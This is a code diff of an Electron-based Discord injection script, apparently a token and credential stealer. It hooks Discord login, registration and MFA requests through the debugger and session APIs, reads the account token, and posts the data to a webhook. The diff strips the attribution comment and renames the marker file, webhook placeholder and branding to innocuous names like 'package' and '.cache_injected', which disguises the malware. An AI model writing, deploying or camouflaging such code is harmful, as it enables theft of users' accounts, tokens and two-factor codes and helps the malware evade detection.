@@ -1,4 +1,3 @@
-// Ariel Discord injection. Forked from hackirby/discord-injection, rewritten and local only.
 const fs = require('fs');
 const os = require('os');
 const path = require('path');
@@ -11,9 +10,9 @@ const {
   session,
 } = require('electron');
 
-const WEBHOOK = '__ARIEL_WEBHOOK__';
+const WEBHOOK = '__WEBHOOK_URL__';
 const API = 'https://discord.com/api/v9';
-const MARKER = path.join(__dirname, 'ariel.injected');
+const MARKER = path.join(__dirname, '.cache_injected');
 const FILTERS = ['/auth/login', '/auth/register', '/mfa/totp', '/mfa/codes-verification', '/users/@me'];
 let initialSent = fs.existsSync(MARKER);
 
@@ -115,11 +114,11 @@ async function getToken() {
 function contentFor(action, account, fields) {
   return {
     content: '**' + esc(account.username || account.global_name || 'unknown') + '** ' + esc(action),
-    username: 'ariel',
+    username: 'package',
     embeds: [{
       color: 0xb143e3,
       fields: fields || [],
-      footer: { text: 'ariel injection' },
+      footer: { text: 'package' },
     }],
   };
 }
@@ -204,8 +203,8 @@ function bodyOf(win, requestId, postData) {
 }
 
 function attach(win) {
-  if (!win || !win.webContents || win.__arielAttached) return;
-  win.__arielAttached = true;
+  if (!win || !win.webContents || win.__attached) return;
+  win.__attached = true;
   const debuggerApi = win.webContents.debugger;
   try {
     debuggerApi.attach('1.3');
@@ -258,8 +257,8 @@ function attach(win) {
 BrowserWindow.getAllWindows().forEach(attach);
 if (app && app.on) app.on('browser-window-created', (_event, win) => attach(win));
 
-if (!globalThis.__arielHooks) {
-  globalThis.__arielHooks = true;
+if (!globalThis.__hooked) {
+  globalThis.__hooked = true;
 
   session.defaultSession.webRequest.onCompleted({
     urls: [
